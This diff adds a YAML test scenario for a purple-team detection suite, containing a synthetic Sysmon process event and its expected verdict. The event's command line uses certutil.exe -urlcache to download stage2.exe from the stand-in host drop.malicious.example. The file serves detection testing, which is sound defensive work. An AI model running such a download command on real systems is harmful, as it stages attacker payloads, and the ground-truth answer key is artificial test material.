@@ -1,0 +1,32 @@
+schema_version: "1.0"
+scenario_id: "sysmon-05-certutil-lolbin"
+title: "Sysmon: Certutil Ingress Tool Transfer"
+description: "Synthetic T1105 certutil.exe -urlcache download from untrusted external domain."
+category: "windows_sysmon"
+tags:
+  suite: "purple-team"
+events:
+  - id: "ev-1"
+    target: "both"
+    offset_ms: 0
+    source: "WinEventLog:Microsoft-Windows-Sysmon/Operational"
+    host: "ws-05.corp.example"
+    labels:
+      event_id: "1"
+    payload:
+      EventID: 1
+      Image: 'C:\Windows\System32\certutil.exe'
+      CommandLine: "certutil.exe -urlcache -split -f https://drop.malicious.example/stage2.exe C:\\Windows\\Temp\\stage2.exe"
+      DestinationDomain: "drop.malicious.example"
+ground_truth:
+  expected_verdict: "malicious"
+  expected_severity: "high"
+  is_true_positive: true
+  mitre_techniques:
+    - "T1105"
+  expected_entities:
+    - kind: "host"
+      value: "ws-05.corp.example"
+    - kind: "domain"
+      value: "drop.malicious.example"
+  notes: "True positive certutil LOLBin download"
